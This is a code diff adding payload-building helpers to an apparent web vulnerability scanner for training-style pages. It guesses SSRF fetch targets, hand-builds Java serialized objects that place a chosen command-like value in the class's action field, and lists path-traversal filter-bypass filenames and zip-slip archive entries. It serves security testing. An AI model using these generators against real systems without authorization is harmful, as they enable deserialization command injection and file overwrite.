@@ -590,3 +590,325 @@ def flag_value(body: str) -> str:
                 and str(val).lower() not in ("true", "false"):
             return str(val).strip()
     return ""
+
+
+# ---------------------------------------------------------------------------
+# Page-shape candidates: SSRF sibling/page URLs, Java gadget class,
+# multipart upload forms (generic catalog shapes, no lesson names)
+# ---------------------------------------------------------------------------
+
+def page_text(page_body: str) -> str:
+    """Visible text of a catalog page (tags stripped, entities decoded)."""
+    import html as _html
+
+    text = re.sub(r"<script.*?</script>|<style.*?</style>", " ",
+                  page_body or "", flags=re.IGNORECASE | re.DOTALL)
+    text = re.sub(r"<[^>]+>", " ", text)
+    return re.sub(r"\s+", " ", _html.unescape(text)).strip()
+
+
+_SIBLING_STOP = {"the", "a", "an", "this", "that", "image", "picture",
+                 "file", "resource", "resources", "page", "information",
+                 "request", "other", "things", "internal", "external",
+                 "data", "content", "server", "browser"}
+
+
+def ssrf_sibling_candidates(original: str, page_body: str) -> list:
+    """Same-directory sibling resources for a relative fetch value.
+
+    A fetch form whose value is a relative resource path
+    (``images/tom.png``) is often whitelisted to that directory;
+    loopback payloads are rejected but a sibling resource the page
+    itself names (``display Jerry``, an element id ending
+    ``_display_jerry``, or another ``images/*.png`` path in the
+    page) is fetched server-side. Candidates are bounded and never
+    include the original basename.
+    """
+    value = str(original or "").strip()
+    m = re.match(r"^((?:[\w.-]+/)*)([\w-]+)(\.[A-Za-z0-9]{2,5})$", value)
+    if not m or "://" in value:
+        return []
+    directory, base, ext = m.group(1), m.group(2).lower(), m.group(3)
+    names: Dict[str, None] = {}
+
+    def add(name: str):
+        name = (name or "").strip().lower()
+        if name and name != base and name not in _SIBLING_STOP \
+                and re.fullmatch(r"[a-z0-9_-]+", name):
+            names.setdefault(name, None)
+
+    body = page_body or ""
+    # Other same-directory resources referenced by the page.
+    if directory:
+        for hit in re.findall(
+                re.escape(directory) + r"([\w-]+)" + re.escape(ext),
+                body, re.IGNORECASE):
+            add(hit)
+    text = page_text(body)
+    for hit in re.findall(
+            r"\b(?:display|show)\s+(?:the\s+)?([A-Za-z][\w-]{1,30})\b",
+            text):
+        add(hit)
+    # Element ids that encode a display/fetch target as last token.
+    for element_id in re.findall(r'id\s*=\s*["\']([^"\']+)["\']', body):
+        tokens = [t for t in re.split(r"[_-]+", element_id.lower())
+                  if t]
+        if any(t in ("display", "show", "fetch", "load")
+               for t in tokens[:-1]):
+            add(tokens[-1])
+    for hit in re.findall(
+            r"\b(?:fetch|load|get|retrieve)\s+(?:the\s+)?"
+            r"([A-Za-z][\w-]{1,30})\b", text):
+        add(hit)
+    return [f"{directory}{name}{ext}" for name in list(names)[:6]]
+
+
+_FETCH_CONTEXT_RE = re.compile(
+    r"\b(?:fetch|gets? information from|information from|"
+    r"request to|load|retrieve|download)\b[^.!?]{0,40}$",
+    re.IGNORECASE)
+
+
+def ssrf_page_urls(page_body: str, target_url: str = "") -> list:
+    """Absolute URLs the page presents as a server-side fetch target.
+
+    Only URLs whose surrounding text carries a fetch verb qualify
+    (reference/how-to links do not); same-origin URLs are left to
+    the loopback family. Bounded to three.
+    """
+    from urllib.parse import urlparse
+
+    text = page_text(page_body)
+    target_host = urlparse(target_url or "").netloc.lower()
+    out: Dict[str, None] = {}
+    for m in re.finditer(r"https?://[^\s\"'<>)\]]+", text):
+        url = m.group(0).rstrip(".,;")
+        if urlparse(url).netloc.lower() == target_host:
+            continue
+        if re.search(r"\.(?:html?|md|pdf|css|js)$", url, re.IGNORECASE):
+            continue
+        context = text[max(0, m.start() - 70):m.start()]
+        if not _FETCH_CONTEXT_RE.search(context):
+            continue
+        out.setdefault(url, None)
+        if len(out) >= 3:
+            break
+    return list(out)
+
+
+def delay_seconds(page_body: str, default: int = 5) -> int:
+    m = re.search(r"delay[^0-9]{0,60}(\d{1,2})\s*second",
+                  page_text(page_body), re.IGNORECASE)
+    if m:
+        return max(3, min(8, int(m.group(1))))
+    return default
+
+
+_JAVA_FIELD_RE = re.compile(
+    r"\bprivate\s+(?!static\b|final\s+static\b)"
+    r"([\w.]+(?:<[^>]+>)?)\s+(\w+)\s*;")
+
+
+def parse_java_serializable(page_body: str) -> Optional[Dict[str, Any]]:
+    """Serializable class definition printed in a catalog page.
+
+    Returns {package, class, uid, fields:[(type, name)]} or None.
+    Training/catalog pages commonly print the gadget class source;
+    that printed contract is the generic shape a scanner can build
+    a serialized object from without lesson-specific knowledge.
+    """
+    text = page_text(page_body)
+    pkg = re.search(r"\bpackage\s+([\w.]+)\s*;", text)
+    cls = re.search(r"\bclass\s+(\w+)\s+implements\s+Serializable\b",
+                    text)
+    if not pkg or not cls:
+        return None
+    uid_m = re.search(r"serialVersionUID\s*=\s*(-?\d+)\s*L?\s*;", text)
+    fields = []
+    for ftype, fname in _JAVA_FIELD_RE.findall(text):
+        if fname == "serialVersionUID":
+            continue
+        fields.append((ftype.split("<")[0], fname))
+    if not fields:
+        return None
+    return {"package": pkg.group(1), "class": cls.group(1),
+            "uid": int(uid_m.group(1)) if uid_m else None,
+            "fields": fields[:12]}
+
+
+def java_uid_candidates(page_uid) -> list:
+    """Printed UID first, then small variants (pages go stale)."""
+    out: Dict[int, None] = {}
+    for uid in (page_uid, 1, 2, 0, 3):
+        if isinstance(uid, int):
+            out.setdefault(uid, None)
+    return list(out)[:5]
+
+
+_ACTION_FIELD_RE = re.compile(r"action|command|exec|cmd|script",
+                              re.IGNORECASE)
+_JAVA_PRIMITIVE = {"boolean": ("Z", 1), "byte": ("B", 1),
+                   "char": ("C", 2), "short": ("S", 2),
+                   "int": ("I", 4), "long": ("J", 8),
+                   "float": ("F", 4), "double": ("D", 8)}
+_JAVA_OBJECT_SIG = {
+    "String": "Ljava/lang/String;",
+    "LocalDateTime": "Ljava/time/LocalDateTime;",
+    "LocalDate": "Ljava/time/LocalDate;",
+    "Instant": "Ljava/time/Instant;",
+    "Integer": "Ljava/lang/Integer;", "Long": "Ljava/lang/Long;",
+    "Boolean": "Ljava/lang/Boolean;", "Double": "Ljava/lang/Double;",
+    "Object": "Ljava/lang/Object;",
+}
+
+
+def _java_utf(text: str) -> bytes:
+    raw = text.encode("utf-8", "ignore")[:65535]
+    return len(raw).to_bytes(2, "big") + raw
+
+
+def _java_time_ser(ftype: str, now) -> bytes:
+    """java.time.Ser externalizable stream for a current timestamp.
+
+    Freshness-checking readObject implementations reject stale or
+    null timestamps, so time fields carry the scan-time clock.
+    """
+    if ftype == "LocalDateTime":
+        payload = (b"\x05" + now.year.to_bytes(4, "big", signed=True)
+                   + bytes([now.month, now.day, now.hour, now.minute,
+                            now.second])
+                   + (now.microsecond * 1000).to_bytes(4, "big"))
+    elif ftype == "LocalDate":
+        payload = (b"\x03" + now.year.to_bytes(4, "big", signed=True)
+                   + bytes([now.month, now.day]))
+    else:  # Instant
+        import calendar
+
+        epoch = calendar.timegm(now.timetuple())
+        payload = (b"\x02" + epoch.to_bytes(8, "big", signed=True)
+                   + (now.microsecond * 1000).to_bytes(4, "big"))
+    return (b"\x73\x72" + _java_utf("java.time.Ser")
+            + bytes.fromhex("955d84ba1b2248b2")
+            + b"\x0c\x00\x00\x78\x70\x77" + bytes([len(payload)])
+            + payload + b"\x78")
+
+
+def build_java_serialized(class_info: Dict[str, Any], uid: int,
+                          action_value: str, now=None) -> str:
+    """Base64 Java-serialized object for a page-printed class.
+
+    The action/command-shaped String field carries ``action_value``
+    (callers use a harmless ``sleep N`` / ``echo`` differential);
+    other Strings are benign, time fields are current, remaining
+    object fields are null, primitives are zero/false.
+    """
+    import base64 as _b64
+    import datetime as _dt
+
+    now = now or _dt.datetime.now()
+    fields = list(class_info.get("fields") or [])
+    string_fields = [n for t, n in fields if t == "String"]
+    action_field = next(
+        (n for n in string_fields if _ACTION_FIELD_RE.search(n)),
+        string_fields[-1] if string_fields else None)
+    # Java stream order: primitives by name, then objects by name.
+    prims = sorted((f for f in fields if f[0] in _JAVA_PRIMITIVE),
+                   key=lambda f: f[1])
+    objects = sorted((f for f in fields
+                      if f[0] not in _JAVA_PRIMITIVE),
+                     key=lambda f: f[1])
+    ordered = prims + objects
+    out = bytearray(b"\xac\xed\x00\x05\x73\x72")
+    out += _java_utf(f"{class_info['package']}.{class_info['class']}")
+    out += int(uid).to_bytes(8, "big", signed=True)
+    out += b"\x02" + len(ordered).to_bytes(2, "big")
+    for ftype, fname in ordered:
+        if ftype in _JAVA_PRIMITIVE:
+            out += _JAVA_PRIMITIVE[ftype][0].encode() + _java_utf(fname)
+        else:
+            sig = _JAVA_OBJECT_SIG.get(
+                ftype.rsplit(".", 1)[-1],
+                "L" + ftype.replace(".", "/") + ";")
+            out += b"L" + _java_utf(fname) + b"\x74" + _java_utf(sig)
+    out += b"\x78\x70"
+    for ftype, fname in ordered:
+        if ftype in _JAVA_PRIMITIVE:
+            out += b"\x00" * _JAVA_PRIMITIVE[ftype][1]
+        elif ftype == "String":
+            value = action_value if fname == action_field else "wrtest"
+            out += b"\x74" + _java_utf(value)
+        elif ftype in ("LocalDateTime", "LocalDate", "Instant"):
+            out += _java_time_ser(ftype, now)
+        else:
+            out += b"\x70"  # TC_NULL
+    return _b64.b64encode(bytes(out)).decode()
+
+
+def multipart_forms(page_body: str, page_url: str) -> list:
+    """Forms carrying a file input: action + field descriptors.
+
+    Each field keeps name/type/id/value: some pages rename the
+    file part to the input id via JS before submit, so both names
+    are candidate part names for the scanner to differential-test.
+    """
+    from urllib.parse import urljoin
+
+    forms = []
+    for match in re.finditer(r"<form\b([^>]*)>(.*?)</form>",
+                             page_body or "",
+                             re.IGNORECASE | re.DOTALL):
+        attrs, inner = match.group(1), match.group(2)
+        fields = []
+        for tag in re.finditer(r"<input\b[^>]*>", inner, re.IGNORECASE):
+            raw = tag.group(0)
+
+            def attr(key, raw=raw):
+                m = re.search(key + r"\s*=\s*[\"']([^\"']*)[\"']", raw,
+                              re.IGNORECASE)
+                return m.group(1) if m else ""
+
+            if attr("name"):
+                fields.append({"name": attr("name"),
+                               "type": (attr("type") or "text").lower(),
+                               "id": attr("id"),
+                               "value": attr("value")})
+        if not any(f["type"] == "file" for f in fields):
+            continue
+        action_m = re.search(r"action\s*=\s*[\"']([^\"']*)[\"']", attrs,
+                             re.IGNORECASE)
+        forms.append({
+            "action": urljoin(page_url,
+                              action_m.group(1)) if action_m
+            else page_url,
+            "fields": fields})
+    return forms[:6]
+
+
+def traversal_name_variants(canary: str) -> list:
+    """Upload name traversal variants (plain, then filter-bypass)."""
+    return [f"../{canary}", f"....//{canary}", f"..././{canary}",
+            f"..;/{canary}", f"..%2f{canary}", f"..\\{canary}"]
+
+
+def zip_slip_entries(page_body: str, canary: str) -> list:
+    """Archive entry names traversing to page-mentioned image paths."""
+    paths: Dict[str, None] = {}
+    for path in re.findall(
+            r"(/[\w.-]+(?:/[\w.-]+)+\.(?:jpe?g|png|gif))",
+            page_text(page_body)):
+        path = re.sub(r"^(?:/\.\.)+", "", path)
+        paths.setdefault(path, None)
+    ranked = sorted(paths, key=lambda p: -p.count("/"))
+    entries = ["../" * 8 + path.lstrip("/") for path in ranked[:2]]
+    entries.append(f"../{canary}")
+    return entries[:3]
+
+
+def zip_bytes(entry_name: str, content: bytes) -> bytes:
+    import io
+    import zipfile
+
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w") as archive:
+        archive.writestr(entry_name, content)
+    return buf.getvalue()
